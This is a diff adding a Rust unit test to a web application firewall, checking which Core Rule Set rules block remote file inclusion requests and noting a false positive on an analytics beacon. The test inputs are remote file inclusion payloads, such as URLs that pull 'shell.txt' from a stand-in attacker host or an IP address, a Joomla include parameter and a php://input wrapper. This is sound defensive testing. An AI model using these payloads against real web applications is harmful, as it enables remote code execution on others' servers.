@@ -824,6 +824,45 @@ mod tests {
         }
     }
 
+    /// Which rule refuses which remote file inclusion shape at the default
+    /// paranoia level 1 (docs/benchmarks/evaluation.md, "931120 keeps
+    /// blocking alone"): a URL to a domain name ending in `?` is refused by
+    /// 931120 alone, which is why it blocks alone (931130, the off-domain
+    /// rule, runs from paranoia level 2, and the semantic engine has no
+    /// remote-inclusion reading); a URL to an IP address by 931100; a known
+    /// include parameter by 931110; a stream wrapper by the semantic rules.
+    #[test]
+    fn rfi_shapes_and_the_rules_that_refuse_them() {
+        let config = config(true);
+        let (waf, _) = waf_for(&config, "[defaults]\nwaf = { mode = \"block\" }\n");
+        let app = scope("app", None);
+        let rules = |uri: &str| {
+            verdict(&waf, Some(&app), "GET", uri, None, b"")
+                .map(|v| v.rules)
+                .unwrap_or_default()
+        };
+        assert_eq!(
+            rules("/index.php?page=http://evil.example/shell.txt?"),
+            ["931120"]
+        );
+        for (uri, rule) in [
+            ("/index.php?page=http://203.0.113.9/shell.txt?", "931100"),
+            (
+                "/index.php?mosConfig_absolute_path=http://evil.example/shell.txt?",
+                "931110",
+            ),
+            ("/index.php?page=php://input", "210005"),
+        ] {
+            let got = rules(uri);
+            assert!(got.iter().any(|r| r == rule), "{uri}: {got:?}");
+        }
+        // The price: a page URL ending in `?` in an analytics beacon.
+        assert_eq!(
+            rules("/collect?v=2&tid=UA-1&dl=https%3A%2F%2Fshop.example%2Fcart%3F"),
+            ["931120"]
+        );
+    }
+
     /// The proxy scopes' restricted headers are the CRS's (rule 901165)
     /// less `Content-Encoding`, so that a CRS update to the list is seen.
     #[test]
